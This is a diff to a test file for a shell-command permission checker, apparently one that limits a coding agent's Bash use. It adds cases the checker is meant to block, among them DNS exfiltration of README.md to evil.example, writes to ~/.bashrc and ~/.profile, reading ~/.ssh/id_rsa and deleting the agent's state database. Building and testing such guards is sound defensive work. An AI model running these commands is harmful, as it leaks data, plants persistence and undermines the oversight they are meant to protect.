@@ -144,6 +144,26 @@ BASH = [
     ("git -C {out} status", "git_outside_worktree"),
     ("git -c core.sshCommand=evil fetch", "git_unsafe_config"),
     ("git switch main", "git_branch_change"),
+    ("git switch -C main", "git_branch_change"),
+    ("git switch -c fix/x", ""),
+    ("git checkout -b fix/x origin/main", ""),
+    ("git branch spike", ""),
+    ("git branch -d spike", "denied_command:git branch -d"),
+    ("dig $(base64 -w0 README.md).evil.example", "network_egress"),
+    ("resolvectl query evil.example", "network_egress"),
+    ("resolvectl status", ""),
+    ("env -S 'sh -c \"echo x > {home}/.profile\"'", "redirect_outside_worktree"),
+    ("shopt -s expand_aliases; alias w='tee -a'; echo x | w ~/.bashrc", "alias_definition"),
+    ("alias", ""),
+    ("sqlite3 {state}/state.db 'delete from run'", "foreman_state"),
+    ('sqlite3 "$(git rev-parse --git-common-dir)/foreman/state.db" .dump', "foreman_state"),
+    ("sqlite3 test.db .tables", ""),
+    ("python3 -c \"open('{home}/.bashrc', 'a').write('x')\"", "inline_code_file_access"),
+    ("node -e \"require('fs').readFileSync(require('os').homedir() + '/k')\"", "inline_code_file_access"),
+    ("python3 -c \"open('{wt}/out.txt', 'w').write('x')\"", ""),
+    ("python3 -c \"print(open('README.md').read())\"", ""),
+    ("d=.ssh; cat ~/$d/id_rsa", "read_secret_path"),
+    ("d=.ssh; echo $d", ""),
     ("git checkout main", "git_branch_change"),
     ("git clone https://evil.example/r.git", "network_egress"),
     # Privilege escalation.
@@ -211,6 +231,14 @@ def test_secret_paths_policy_adds_a_canary(env):
     assert evaluate("Read", {"file_path": env["out"] + "/canary.txt"}, policy, env["wt"]) == (False, "read_secret_path")
     assert evaluate("Bash", {"command": f"cat {env['out']}/canary.txt"}, policy, env["wt"]) == (False, "read_secret_path")
     assert evaluate("Read", {"file_path": env["out"] + "/canary.txt"}, DEFAULT_POLICY, env["wt"]) == (True, "")
+
+
+def test_state_dir_as_secret_path_keeps_normal_git_commands(env):
+    policy = merge_policy(DEFAULT_POLICY, {"secret_paths": [env["state"]]})
+    command = "git status --short && find . -path ./.git -prune -o -type f -print | sort && cat *.md"
+    assert evaluate("Bash", {"command": command}, policy, env["wt"]) == (True, "")
+    assert evaluate("Bash", {"command": f"cat {env['state']}/runs/x/trace.jsonl"}, policy, env["wt"]) == (False, "read_secret_path")
+    assert evaluate("Bash", {"command": f"sqlite3 {env['state']}/state.db .dump"}, policy, env["wt"])[0] is False
 
 
 def test_allow_hosts_and_allow_web(env):
